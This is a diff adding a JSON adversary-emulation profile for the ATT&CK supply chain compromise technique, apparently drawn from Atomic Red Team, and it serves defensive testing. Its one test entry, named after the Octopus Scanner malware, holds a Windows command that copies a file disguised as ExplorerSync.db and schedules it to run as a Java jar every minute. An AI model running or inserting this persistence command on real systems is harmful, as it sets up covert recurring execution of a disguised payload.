@@ -1,0 +1,23 @@
+{
+  "profile_id": "profile_t1195",
+  "name": "T1195: Supply Chain Compromise",
+  "tactical_phase": "Host Validation",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1195.",
+  "technique_ids": [
+    "T1195"
+  ],
+  "chain_sequence": [
+    1
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1195",
+      "technique_name": "Supply Chain Compromise",
+      "name": "Octopus Scanner Malware Open Source Supply Chain",
+      "auto_generated_guid": "82a9f001-94c5-495e-9ed5-f530dbded5e2",
+      "executor": "command_prompt",
+      "command": "copy %temp%\\ExplorerSync.db %temp%\\..\\Microsoft\\ExplorerSync.db\nschtasks /create /tn ExplorerSync /tr \"javaw -jar %temp%\\..\\Microsoft\\ExplorerSync.db\" /sc MINUTE /f\n"
+    }
+  ]
+}
